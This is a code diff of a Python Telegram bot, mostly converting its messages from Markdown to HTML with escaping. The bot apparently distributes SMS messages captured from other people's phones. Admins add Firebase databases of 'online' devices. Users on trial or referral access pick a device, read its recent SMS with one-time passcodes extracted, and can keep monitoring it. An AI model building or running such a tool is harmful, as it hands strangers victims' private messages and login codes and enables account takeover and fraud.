-            f"🔗 Firebases: `{len(global_fb_list)}`\n"
-            f"🔗 Force-join channels: `{len(REQUIRED_CHANNELS)}`\n"
-            f"💾 Active sessions: `{len(user_sessions)}`\n"
-            f"📨 Active SMS monitors: `{len(sms_monitor_tasks)}`\n"
-            f"🔐 Captcha: `{'ON' if captcha_enabled else 'OFF'}`",
-            parse_mode="Markdown", reply_markup=admin_back_kb())
+            f"📊 <b>{BRAND_NAME} — Bot Statistics</b>\n\n"
+            f"👥 Total users: <code>{len(known_users)}</code>\n"
+            f"🔗 Firebases: <code>{len(global_fb_list)}</code>\n"
+            f"🔗 Force-join channels: <code>{len(REQUIRED_CHANNELS)}</code>\n"
+            f"💾 Active sessions: <code>{len(user_sessions)}</code>\n"
+            f"📨 Active SMS monitors: <code>{len(sms_monitor_tasks)}</code>\n"
+            f"🔐 Captcha: <code>{'ON' if captcha_enabled else 'OFF'}</code>",
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
         return
 
     if data == "admin_add_firebase":
         if len(global_fb_list) >= MAX_FIREBASES:
-            await q.answer(f"Max {MAX_FIREBASES} Firebase allowed.", show_alert=True)
+            await q.answer(
+                f"Max {MAX_FIREBASES} Firebase allowed.", show_alert=True
+            )
             return
         context.user_data["admin_action"] = "add_firebase"
         await q.edit_message_text(
-            "➕ *Add Firebase*\n\n"
+            "➕ <b>Add Firebase</b>\n\n"
             "Firebase Realtime Database URL bhejein.\n"
-            "Example: `https://xxx-default-rtdb.firebaseio.com`",
-            parse_mode="Markdown", reply_markup=admin_back_kb())
+            "Example: <code>https://xxx-default-rtdb.firebaseio.com</code>",
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
         return
 
     if data == "admin_manage_fb":
@@ -2556,18 +3055,23 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 await q.answer("Invalid Firebase.", show_alert=True)
                 return
             url, tag = global_fb_list[idx]
-            await q.edit_message_text(f"⏳ Refreshing `{tag}`...")
+            await q.edit_message_text(f"⏳ Refreshing <code>{_esc(tag)}</code>...", parse_mode="HTML")
             await refresh_global_device_cache()
             _last_refresh_time = time.monotonic()
             text = _build_admin_fb_text()
-            await q.edit_message_text(text, parse_mode="Markdown",
-                                      reply_markup=admin_firebases_kb())
+            await q.edit_message_text(
+                text,
+                parse_mode="HTML",
+                reply_markup=admin_firebases_kb(),
+            )
             await _start_admin_panel_live_task(
-                context.bot, uid, q.message.chat_id, q.message.message_id)
+                context.bot, uid, q.message.chat_id, q.message.message_id
+            )
         except Exception as e:
             logger.error("admin_fb_refresh: %s", e)
-            await q.edit_message_text("❌ Refresh failed.",
-                                      reply_markup=admin_firebases_kb())
+            await q.edit_message_text(
+                "❌ Refresh failed.", reply_markup=admin_firebases_kb()
+            )
         return
 
     if data.startswith("admin_fb_delete:"):
@@ -2580,9 +3084,11 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             _retag_global_firebases()
             _save_global_firebases()
             await q.edit_message_text(
-                f"🗑 *Deleted*\n\nRemoved: `{removed[1]}`\n"
+                f"🗑 <b>Deleted</b>\n\nRemoved: <code>{_esc(removed[1])}</code>\n"
                 f"Remaining: {len(global_fb_list)}/{MAX_FIREBASES}",
-                parse_mode="Markdown", reply_markup=admin_firebases_kb())
+                parse_mode="HTML",
+                reply_markup=admin_firebases_kb(),
+            )
         except Exception as e:
             logger.error("admin_fb_delete: %s", e)
             await q.answer("Delete failed.", show_alert=True)
@@ -2600,11 +3106,13 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             online = int(counts.get("online", 0))
             offline = int(counts.get("offline", 0))
             await q.edit_message_text(
-                f"📋 *{tag}*\n\n"
-                f"🟢 Online: `{online}`\n🔴 Offline: `{offline}`\n"
-                f"📊 Total: `{online + offline}`\n"
-                f"🕒 `{global_device_cache.get('updated_at', '')}`",
-                parse_mode="Markdown", reply_markup=admin_firebases_kb())
+                f"📋 <b>{_esc(tag)}</b>\n\n"
+                f"🟢 Online: <code>{online}</code>\n🔴 Offline: <code>{offline}</code>\n"
+                f"📊 Total: <code>{online + offline}</code>\n"
+                f"🕒 <code>{_esc(global_device_cache.get('updated_at', ''))}</code>",
+                parse_mode="HTML",
+                reply_markup=admin_firebases_kb(),
+            )
         except Exception as e:
             logger.error("admin_fb_info: %s", e)
             await q.answer("Load failed.", show_alert=True)
@@ -2612,31 +3120,36 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     if data == "admin_channels":
         if REQUIRED_CHANNELS:
-            lines = ["📋 *Force-Join Channels*\n"]
+            lines = ["📋 <b>Force-Join Channels</b>\n"]
             for i, channel in enumerate(REQUIRED_CHANNELS, 1):
-                lines.append(f"{i}. `{channel.get('label', channel.get('id'))}`")
+                lines.append(f"{i}. <code>{_esc(channel.get('label', channel.get('id')))}</code>")
             text = "\n".join(lines)
         else:
-            text = "📋 *Force-Join Channels*\n\nNo channels configured."
-        await q.edit_message_text(text, parse_mode="Markdown",
-                                  reply_markup=admin_channels_kb())
+            text = "📋 <b>Force-Join Channels</b>\n\nNo channels configured."
+        await q.edit_message_text(
+            text, parse_mode="HTML", reply_markup=admin_channels_kb()
+        )
         return
 
     if data == "admin_add_channel":
         context.user_data["admin_action"] = "add_channel"
         await q.edit_message_text(
-            "➕ *Add Force-Join Channel*\n\n"
-            "Channel username bhejein, example: `@mychannel`\n"
+            "➕ <b>Add Force-Join Channel</b>\n\n"
+            "Channel username bhejein, example: <code>@mychannel</code>\n"
             "Bot ko us channel ka administrator hona chahiye.",
-            parse_mode="Markdown", reply_markup=admin_back_kb())
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
         return
 
     if data == "admin_broadcast":
         context.user_data["admin_action"] = "broadcast"
         await q.edit_message_text(
-            "📢 *Broadcast*\n\n"
+            "📢 <b>Broadcast</b>\n\n"
             "Broadcast message bhejein. Sabhi users ko send hoga.",
-            parse_mode="Markdown", reply_markup=admin_back_kb())
+            parse_mode="HTML",
+            reply_markup=admin_back_kb(),
+        )
         return
 
     if data.startswith("admin_remove_channel:"):
@@ -2645,15 +3158,17 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             removed = REQUIRED_CHANNELS.pop(index)
             _save_required_channels()
             await q.edit_message_text(
-                f"✅ Removed: `{removed.get('label', removed.get('id'))}`",
-                parse_mode="Markdown", reply_markup=admin_channels_kb())
+                f"✅ Removed: <code>{_esc(removed.get('label', removed.get('id')))}</code>",
+                parse_mode="HTML",
+                reply_markup=admin_channels_kb(),
+            )
         except (ValueError, IndexError):
             await q.answer("Invalid channel.", show_alert=True)
         return
 
 
 # ============================================================
-# SMS VIEW
+# SMS VIEW (HTML — SAFE)
 # ============================================================
 async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str] = None):
     fb_url = info.get("fb_url", "")
@@ -2666,12 +3181,24 @@ async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str
         if not fb_url:
             await _safe_edit_callback_message(
                 q,
-                "❌ *Device info missing.*\n\nPlease tap REFRESH.",
-                parse_mode="Markdown",
-                reply_markup=InlineKeyboardMarkup([
-                    [InlineKeyboardButton("🔄 REFRESH", callback_data="scan_active")],
-                    [InlineKeyboardButton("🎲 GENERATE AGAIN", callback_data="generate_number")],
-                ]))
+                "❌ <b>Device info missing.</b>\n\nPlease tap REFRESH.",
+                parse_mode="HTML",
+                reply_markup=InlineKeyboardMarkup(
+                    [
+                        [
+                            InlineKeyboardButton(
+                                "🔄 REFRESH", callback_data="scan_active"
+                            )
+                        ],
+                        [
+                            InlineKeyboardButton(
+                                "🎲 GENERATE AGAIN",
+                                callback_data="generate_number",
+                            )
+                        ],
+                    ]
+                ),
+            )
             return
         real_cid = parsed_cid
         tag = parsed_tag
@@ -2686,46 +3213,52 @@ async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str
     if not pairs:
         await _safe_edit_callback_message(
             q,
-            f"📭 *No SMS records found.*\n\n"
-            f"🌐 Firebase: `{tag}`\n"
-            f"📱 Device: `{real_cid}`",
-            parse_mode="Markdown",
-            reply_markup=sms_view_kb(device_id))
+            f"📭 <b>No SMS records found.</b>\n\n"
+            f"🌐 Firebase: <code>{_esc(tag)}</code>\n"
+            f"📱 Device: <code>{_esc(real_cid)}</code>",
+            parse_mode="HTML",
+            reply_markup=sms_view_kb(device_id),
+        )
         return
 
-    lines = [f"📩 LAST {len(pairs)} SMS", "",
-             "━━━━━━━━━━━━━━━━━━━━━━━",
-             f"🌐 Firebase: {tag}",
-             f"📱 Device: {real_cid}",
-             "━━━━━━━━━━━━━━━━━━━━━━━"]
+    lines = [
+        f"📩 <b>LAST {len(pairs)} SMS</b>",
+        "",
+        "━━━━━━━━━━━━━━━━━━━━━━━",
+        f"🌐 Firebase: <code>{_esc(tag)}</code>",
+        f"📱 Device: <code>{_esc(real_cid)}</code>",
+        "━━━━━━━━━━━━━━━━━━━━━━━",
+    ]
     circled_numbers = ("①", "②", "③", "④", "⑤")
     for i, (ts_key, m) in enumerate(pairs, 1):
         sender = _extract_msg_sender(m)
         body = _extract_msg_body(m)
         when = _extract_msg_time(m, ts_key)
         otp = _extract_otp(body)
-        number = _extract_number(sender)
         if not body:
             body = "(no message body)"
         lines.append("")
-        lines.append(f"{circled_numbers[i-1] if i <= 5 else f'{i}.'} {sender}")
-        lines.append(f"🕒 {when}")
+        lines.append(f"{circled_numbers[i-1] if i <= 5 else f'{i}.'} {_esc(sender)}")
+        lines.append(f"🕒 {_esc(when)}")
         lines.append("")
-        lines.append(body)
+        lines.append(_esc(body))
         if otp:
             lines.append("")
-            lines.append(f"🔑 OTP: `{otp}`")
+            lines.append(f"🔑 OTP: <code>{_esc(otp)}</code>")
     lines.append("")
     lines.append("━━━━━━━━━━━━━━━━━━━━━━━")
     text = "\n".join(lines)
     await _safe_edit_callback_message(
-        q, text, parse_mode="Markdown", reply_markup=sms_view_kb(device_id))
+        q, text, parse_mode="HTML", reply_markup=sms_view_kb(device_id)
+    )
 
 
 # ============================================================
 # USER CALLBACKS
 # ============================================================
-async def scan_active_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def scan_active_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer("Scanning...")
     if not await _require_access(update, context, edit_target=q.message):
@@ -2737,9 +3270,10 @@ async def scan_active_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     if not global_fb_list:
         await _safe_edit_callback_message(
             q,
-            "⚠️ *No Firebase configured.*\n\nAdmin has not added any Firebase yet.",
-            parse_mode="Markdown",
-            reply_markup=connect_inline_kb())
+            "⚠️ <b>No Firebase configured.</b>\n\nAdmin has not added any Firebase yet.",
+            parse_mode="HTML",
+            reply_markup=connect_inline_kb(),
+        )
         return
 
     try:
@@ -2757,17 +3291,20 @@ async def scan_active_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     if not sess["devices"]:
         await _safe_edit_callback_message(
             q,
-            f"⚠️ *No online numbers available.*\n\n"
-            f"🟢 Online: `{sess['online_count']}`\n"
-            f"🔴 Offline: `{sess['offline_count']}`",
-            parse_mode="Markdown",
-            reply_markup=connect_inline_kb())
+            f"⚠️ <b>No online numbers available.</b>\n\n"
+            f"🟢 Online: <code>{sess['online_count']}</code>\n"
+            f"🔴 Offline: <code>{sess['offline_count']}</code>",
+            parse_mode="HTML",
+            reply_markup=connect_inline_kb(),
+        )
         return
 
     await _show_cached_device_list(q, sess)
 
 
-async def device_list_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def device_list_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2781,7 +3318,9 @@ async def device_list_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     await _show_cached_device_list(q, sess)
 
 
-async def device_page_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def device_page_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2797,7 +3336,9 @@ async def device_page_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     await _show_cached_device_list(q, sess)
 
 
-async def device_view_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def device_view_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2809,7 +3350,9 @@ async def device_view_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     await _show_device_view(q, sess, device_id)
 
 
-async def sms_view_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def sms_view_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2835,18 +3378,23 @@ async def sms_view_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         else:
             await _safe_edit_callback_message(
                 q,
-                "❌ *Device not found.*\n\nPlease tap REFRESH.",
-                parse_mode="Markdown",
-                reply_markup=connect_inline_kb())
+                "❌ <b>Device not found.</b>\n\nPlease tap REFRESH.",
+                parse_mode="HTML",
+                reply_markup=connect_inline_kb(),
+            )
             return
     await _show_sms_safe(q, info, device_id)
 
 
-async def sms_refresh_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def sms_refresh_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     await sms_view_callback(update, context)
 
 
-async def sms_monitor_stop_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def sms_monitor_stop_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2856,12 +3404,15 @@ async def sms_monitor_stop_callback(update: Update, context: ContextTypes.DEFAUL
     stop_sms_monitor(uid)
     await _safe_edit_callback_message(
         q,
-        "⛔ *SMS Monitor Stopped*\n\nTap GENERATE NUMBER to start again.",
-        parse_mode="Markdown",
-        reply_markup=device_actions_kb(device_id, "online"))
+        "⛔ <b>SMS Monitor Stopped</b>\n\nTap GENERATE NUMBER to start again.",
+        parse_mode="HTML",
+        reply_markup=device_actions_kb(device_id, "online"),
+    )
 
 
-async def menu_back_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def menu_back_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2869,12 +3420,19 @@ async def menu_back_callback(update: Update, context: ContextTypes.DEFAULT_TYPE)
     uid = q.from_user.id
     touch_sms_monitor(uid)
     text = _bold_blockquote(
-        build_welcome_caption_joined(q.from_user.first_name or "User", uid))
+        build_welcome_caption_joined(q.from_user.first_name or "User", uid)
+    )
     await _safe_edit_callback_message(
-        q, text, parse_mode="HTML", reply_markup=connect_inline_kb())
+        q,
+        text,
+        parse_mode="HTML",
+        reply_markup=connect_inline_kb(),
+    )
 
 
-async def manage_firebase_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def manage_firebase_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2885,9 +3443,10 @@ async def manage_firebase_callback(update: Update, context: ContextTypes.DEFAULT
         sess["fb_list"] = list(global_fb_list)
     await _safe_edit_callback_message(
         q,
-        "🔗 *Manage Firebase*\n\nSelect a Firebase to view or delete.",
-        parse_mode="Markdown",
-        reply_markup=manage_fb_kb(uid))
+        "🔗 <b>Manage Firebase</b>\n\nSelect a Firebase to view or delete.",
+        parse_mode="HTML",
+        reply_markup=manage_fb_kb(uid),
+    )
 
 
 async def add_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -2900,10 +3459,11 @@ async def add_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     sess["awaiting_fb_add"] = True
     await _safe_edit_callback_message(
         q,
-        "➕ *Add Firebase*\n\nSend Firebase Realtime Database URL.\n"
-        "Example: `https://xxx-default-rtdb.firebaseio.com`",
-        parse_mode="Markdown",
-        reply_markup=manage_fb_kb(uid))
+        "➕ <b>Add Firebase</b>\n\nSend Firebase Realtime Database URL.\n"
+        "Example: <code>https://xxx-default-rtdb.firebaseio.com</code>",
+        parse_mode="HTML",
+        reply_markup=manage_fb_kb(uid),
+    )
 
 
 async def scan_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -2921,11 +3481,16 @@ async def scan_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     fb_list = sess.get("fb_list") or list(global_fb_list)
     if idx < 0 or idx >= len(fb_list):
         await _safe_edit_callback_message(
-            q, "❌ Invalid Firebase.", parse_mode="Markdown",
-            reply_markup=manage_fb_kb(uid))
+            q,
+            "❌ Invalid Firebase.",
+            parse_mode="HTML",
+            reply_markup=manage_fb_kb(uid),
+        )
         return
     url, tag = fb_list[idx]
-    await _safe_edit_callback_message(q, f"⏳ Scanning `{tag}`...")
+    await _safe_edit_callback_message(
+        q, f"⏳ Scanning <code>{_esc(tag)}</code>...", parse_mode="HTML"
+    )
     devices = await fetch_devices_from_one(url, tag, only_online=True)
     online, offline = await fetch_counts_from_one(url, tag)
     sess["devices"] = devices or {}
@@ -2937,7 +3502,9 @@ async def scan_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await _show_cached_device_list(q, sess)
 
 
-async def delete_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def delete_fb_callback(
+    update: Update, context: ContextTypes.DEFAULT_TYPE
+):
     q = update.callback_query
     await q.answer()
     if not await _require_access(update, context, edit_target=q.message):
@@ -2952,8 +3519,11 @@ async def delete_fb_callback(update: Update, context: ContextTypes.DEFAULT_TYPE)
     except Exception:
         pass
     await _safe_edit_callback_message(
-        q, "🗑 Firebase removed.", parse_mode="Markdown",
-        reply_markup=manage_fb_kb(uid))
+        q,
+        "🗑 Firebase removed.",
+        parse_mode="HTML",
+        reply_markup=manage_fb_kb(uid),
+    )
 
 
 # ============================================================
@@ -2996,7 +3566,9 @@ async def _post_stop(app):
         if not task.done():
             task.cancel()
     if sms_monitor_tasks:
-        await asyncio.gather(*sms_monitor_tasks.values(), return_exceptions=True)
+        await asyncio.gather(
+            *sms_monitor_tasks.values(), return_exceptions=True
+        )
     sms_monitor_tasks.clear()
     sms_monitor_state.clear()
     logger.info("Shutdown complete.")
@@ -3080,16 +3652,26 @@ def main():
     print(f"  {BRAND_NAME}")
     print(f"  Admins: {ADMIN_IDS}")
     print(f"  Max Firebases: {MAX_FIREBASES}")
-    print(f"  Trial: {NEW_USER_TRIAL_MINUTES} min | Referral: {format_duration_seconds(REFERRAL_SECONDS)}")
+    print(
+        f"  Trial: {NEW_USER_TRIAL_MINUTES} min | Referral: {format_duration_seconds(REFERRAL_SECONDS)}"
+    )
     print("=" * 60)
 
-    app = Application.builder().token(BOT_TOKEN).post_init(_post_init).post_stop(_post_stop).build()
+    app = (
+        Application.builder()
+        .token(BOT_TOKEN)
+        .post_init(_post_init)
+        .post_stop(_post_stop)
+        .build()
+    )
     bot_instance = app.bot
 
     app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CommandHandler("admin", admin_cmd))
     app.add_handler(CallbackQueryHandler(callback_router))
-    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_router))
+    app.add_handler(
+        MessageHandler(filters.TEXT & ~filters.COMMAND, text_router)
+    )
 
     app.add_error_handler(_error_handler)
 
